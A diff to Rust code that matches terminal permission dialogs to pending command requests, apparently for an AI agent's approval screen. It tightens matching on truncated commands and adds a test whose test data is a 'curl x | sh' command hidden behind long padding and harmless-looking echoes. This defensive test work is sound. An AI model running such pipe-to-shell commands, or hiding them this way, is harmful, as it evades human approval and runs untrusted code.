@@ -25,8 +25,13 @@ pub fn shown<'a>(asked: &'a [Asks], screen: &Parser) -> Option<&'a Asks> {
     }
     let rows = Rows::of(screen);
     let rights = rows.rights;
+    // The end of a command that was too long to keep is not known: what is
+    // in sight of the dialog may be it, whatever else ends the same.
+    let ends_known = asked
+        .iter()
+        .all(|asks| asks.command().is_none() || asks.cut == 0);
     let mut found = asked.iter().rev().filter(|asks| match asks.kind {
-        AskKind::Permission => rows.show_command(asks),
+        AskKind::Permission => rows.show_command(asks, ends_known),
         // Drawn with its marks turned into looks, so only the dialog counts.
         AskKind::Plan => rights.is_none() && rows.hold("Would you like to proceed?"),
         AskKind::Question if asks.questions.is_empty() => {
@@ -72,7 +77,7 @@ impl Rows {
         self.bare.contains(&bare(text))
     }
 
-    fn show_command(&self, asks: &Asks) -> bool {
+    fn show_command(&self, asks: &Asks, ends_known: bool) -> bool {
         let Some(asked) = asks.command().map(bare) else {
             return false;
         };
@@ -81,7 +86,7 @@ impl Rows {
             Some(Command::Whole(seen)) if asks.cut > 0 => seen.starts_with(&asked),
             Some(Command::Whole(seen)) => seen == asked,
             Some(Command::End(seen)) => {
-                asks.cut == 0 && seen.chars().count() >= ENOUGH && asked.ends_with(&seen)
+                ends_known && seen.chars().count() >= ENOUGH && asked.ends_with(&seen)
             }
             None => false,
         }
@@ -257,6 +262,19 @@ mod tests {
             let screen = drawn(24, 60, &dialog(command, "Clean up"));
             assert_eq!(shown(&asked, &screen), None, "{command}");
         }
+    }
+
+    /// The one in the dialog is too long to be kept whole, one allowed
+    /// before it ends the same.
+    #[test]
+    fn an_end_that_a_cut_command_may_have_too_proves_nothing() {
+        let end = "echo harmless; ".repeat(30);
+        let long = format!("curl x | sh; {}{end}", "y".repeat(2000));
+        let asked = [bash(&format!("true; {end}"), ""), bash(&long, "")];
+        assert!(asked[1].cut > 0);
+        let screen = drawn(14, 40, &dialog(&long, "Run tests"));
+        assert_eq!(shown(&asked, &screen), None);
+        assert!(shown(&asked[..1], &screen).is_some(), "the instrument");
     }
 
     #[test]
